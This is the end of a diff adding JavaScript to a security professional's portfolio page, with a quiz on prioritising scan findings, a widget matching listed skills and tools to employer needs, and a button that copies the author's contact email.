+    ['Default password on Tomcat Manager', 'Critical', 'Internal application server, reachable from the office network.', 0, 'Anyone who logs in can upload an application and run code on the server. Changing the password takes minutes, so there is no reason to wait.'],
+    ['SMB signing not required', 'Medium', 'Across all workstations.', 1, 'It enables relay attacks, so it matters. But changing it everywhere at once can break older devices. Test on a small group, then roll it out.'],
+    ['Self-signed certificate on a printer', 'Medium', 'Admin page, reachable only from the IT network.', 1, 'A real weakness with little exposure. Replace it in normal maintenance and spend today on the two that give an attacker a server.']];
+  const draw = () => {
+    let done = 0, good = 0;
+    $('again').hidden = true; $('score').textContent = '0 of 5 decided';
+    $('finds').innerHTML = finds.map((f, i) => `<li><div><h3>${f[0]}</h3><p><span class="sev">Scanner says ${f[1]}.</span> ${f[2]}</p></div><div class="pick" role="group" aria-label="${f[0]}">${opts.map((o, j) => `<button type="button" id="f${i}-${j}">${o}</button>`).join('')}</div></li>`).join('');
+    finds.forEach((f, i) => opts.forEach((o, j) => $(`f${i}-${j}`).addEventListener('click', () => {
+      opts.forEach((_, k) => { const b = $(`f${i}-${k}`); b.disabled = true; if (k === f[3]) b.classList.add('right'); else if (k === j) b.classList.add('wrong'); });
+      $(`f${i}-0`).closest('li').insertAdjacentHTML('beforeend', `<p class="why"><strong>${j === f[3] ? 'Same call.' : 'I would say: ' + opts[f[3]].toLowerCase() + '.'}</strong> ${f[4]}</p>`);
+      done++; good += j === f[3];
+      $('score').textContent = done < 5 ? `${done} of 5 decided` : `We agreed on ${good} of 5.` + (good === 5 ? ' We would work well together.' : '');
+      $('again').hidden = done < 5;
+    })));
+  };
+  $('again').addEventListener('click', () => { draw(); $('triage').scrollIntoView(); });
+  draw();
+}
+
+/* ---------- Skills matched to a need ---------- */
+{
+  const tools = ['Nmap', 'Metasploit', 'Burp Suite', 'Wireshark', 'Nessus', 'OpenVAS', 'Kali Linux', 'OWASP Top 10', 'Manual exploitation', 'TCP/IP', 'Enumeration', 'Firewall evasion', 'Packet analysis', 'Log analysis', 'Digital forensics', 'Ubuntu', 'Windows security', 'System hardening', 'Finding prioritisation', 'Remediation guidance', 'Pen test reports'];
+  const needs = [
+    ['Scan our network', [0, 4, 5, 6, 9, 10, 18], 'Done on internal networks', 'At Upgraded Era I scanned internal networks with Nessus and OpenVAS and ranked 20+ vulnerabilities by risk.'],
+    ['Prove what is exploitable', [0, 1, 6, 8, 10, 11], 'From open port to privilege escalation', 'In my lab I exploited Metasploitable 2 for remote code execution, escalated privileges and wrote up the full chain.'],
+    ['Test a web app', [2, 6, 7, 8, 10], 'Certified in application security', 'I hold the Certified AppSec Practitioner and keep practising web attacks on TryHackMe and Hackviser.'],
+    ['Investigate an intrusion', [3, 9, 12, 13, 14], 'Trained with the National Cybercrime Center', 'I studied digital forensics and evidence handling there, and analysed network logs for signs of intrusion.'],
+    ['Harden our systems', [15, 16, 17, 18, 19], 'Findings turned into fixes', 'During my internship I supported the hardening of Linux and Windows systems based on assessment results.'],
+    ['Explain it in writing', [18, 19, 20], 'Reports people can act on', 'I delivered a vulnerability assessment with 15+ findings, each with remediation steps.']];
+  $('tools').innerHTML = tools.map(t => `<li>${t}</li>`).join('');
+  $('need').innerHTML = needs.map((n, i) => `<button type="button" id="n${i}">${n[0]}</button>`).join('');
+  const pick = i => {
+    needs.forEach((_, k) => $('n' + k).setAttribute('aria-pressed', k === i));
+    [...$('tools').children].forEach((li, k) => li.classList.toggle('on', needs[i][1].includes(k)));
+    $('ph').textContent = needs[i][2]; $('pp').textContent = needs[i][3];
+  };
+  needs.forEach((_, i) => $('n' + i).addEventListener('click', () => pick(i)));
+  pick(0);
+}
+
+$('copy').addEventListener('click', async () => {
+  try { await navigator.clipboard.writeText('kareemzykul77@gmail.com'); $('copy').textContent = 'Copied'; }
+  catch { $('copy').textContent = 'Select the address above to copy'; }
+  setTimeout(() => $('copy').textContent = 'Copy email address', 2200);
+});
+}
+</script>
+</body>
+</html>
